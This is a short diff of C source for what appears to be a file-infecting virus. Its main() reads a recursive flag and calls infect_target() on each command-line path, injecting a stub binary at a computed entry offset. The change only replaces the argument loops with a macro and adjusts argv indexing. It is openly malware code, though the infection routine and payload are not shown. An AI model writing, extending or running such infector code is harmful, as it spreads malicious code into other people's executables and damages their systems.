@@ -63,11 +63,12 @@ int main(int argc, char **argv) {
 	bool recursive = false;
 	bool has_targets = false;
 
-	for (int i = 1; i < argc; i++)
+	// for (int i = 1; i < argc; i++)
+	F(i, argc-1)
 	{
-		if (strcmp(argv[i], "-r") == 0)
+		if (strcmp(argv[i+1], "-r") == 0)
 			recursive = true;
-		else if (strcmp(argv[i], "--help") == 0)
+		else if (strcmp(argv[i+1], "--help") == 0)
 		{
 			LOG("Usage: %s [-r] [targets...]\n", argv[0]);
 			return (0);
@@ -83,11 +84,12 @@ int main(int argc, char **argv) {
 	size_t offset = (uintptr_t)site - (uintptr_t)stub_bin - offsetof(struct placeholders, entry);
 	if (has_targets)
 	{
-		for (int i = 1; i < argc; i++)
+		// for (int i = 1; i < argc; i++)
+		F(i, argc-1)
 		{
-			if (argv[i][0] == '-')
+			if (argv[i+1][0] == '-')
 				continue ;
-			infect_target(argv[i], stub_bin, stub_bin_len, offset, recursive);
+			infect_target(argv[i+1], stub_bin, stub_bin_len, offset, recursive);
 		}
 	}
 	else
